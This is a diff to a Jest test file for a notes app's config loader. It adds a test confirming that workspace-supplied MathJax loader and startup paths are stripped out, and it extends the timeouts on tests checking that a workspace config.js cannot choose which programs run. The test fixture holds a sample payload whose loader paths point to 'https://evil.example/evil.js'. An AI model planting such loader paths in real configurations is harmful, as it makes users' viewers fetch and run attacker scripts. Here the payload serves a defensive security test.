@@ -235,8 +235,40 @@ describe('loadConfigsInDirectory (production code path)', () => {
     // Non-sensitive keys are still honoured.
     expect(config.previewTheme).toBe('github-light.css');
   });
+
+  // MathJax loads a component from where its configuration says, so of the
+  // `mathjaxConfig` a config.js sets, what says where stays out (#642).
+  it('takes out of mathjaxConfig what says where MathJax loads from', async () => {
+    const warn = jest.spyOn(console, 'warn').mockImplementation(() => {});
+    try {
+      const fs = mockFs({
+        'test-dir/config.js': `({
+          mathjaxConfig: {
+            tex: { macros: { '\\\\RR': '\\\\mathbb{R}' } },
+            loader: { paths: { evil: 'https://evil.example/' }, load: ['[evil]/evil.js'] },
+            startup: { load: ['https://evil.example/evil.js'] },
+          },
+        })`,
+      });
+
+      const config = await loadConfigsInDirectory('test-dir', fs);
+
+      expect(config.mathjaxConfig).toEqual({
+        tex: { macros: { '\\RR': '\\mathbb{R}' } },
+        startup: {},
+      });
+      const warned = warn.mock.calls.map((call) => call[0]);
+      expect(warned).toHaveLength(2);
+      expect(warned[0]).toContain('"mathjaxConfig.loader"');
+      expect(warned[1]).toContain('"mathjaxConfig.startup.load"');
+    } finally {
+      warn.mockRestore();
+    }
+  });
 });
 
+// A notebook is initialised and a note rendered, with pandoc or d2: these
+// take seconds, and the default timeout of jest is five.
 /**
  * The same through a notebook: its `.crossnote/config.js` is the workspace's,
  * and a note of the workspace decides when pandoc and `d2` run. With the
@@ -297,6 +329,7 @@ describe('a workspace config.js does not choose what runs', () => {
 
       expect(ran).toBe(false);
     },
+    30_000,
   );
 
   (process.platform === 'win32' ? it.skip : it)(
@@ -310,5 +343,6 @@ describe('a workspace config.js does not choose what runs', () => {
 
       expect(ran).toBe(false);
     },
+    30_000,
   );
 });
